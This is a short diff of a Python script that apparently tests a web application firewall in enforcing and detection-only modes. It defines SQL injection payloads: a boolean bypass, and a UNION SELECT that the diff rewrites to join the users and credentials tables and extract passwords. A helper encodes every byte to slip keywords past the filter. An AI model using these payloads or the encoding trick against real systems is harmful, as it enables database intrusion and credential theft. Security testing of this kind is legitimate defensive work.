@@ -47,7 +47,7 @@ ENFORCE = f"http://{HOST}"          # :80  — enforcing WAF
 DETECT = f"http://{HOST}:8080"      # :8080 — detection only
 
 BOOL = "' OR '1'='1"
-UNION = "zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -"
+UNION = "zzz' UNION SELECT u.id,u.username,c.password,u.title,u.department,u.bio,u.status FROM users u JOIN credentials c ON c.user_id=u.id-- -"
 
 
 def enc1(s):   # single-encode EVERY byte, so keyword letters are hidden too
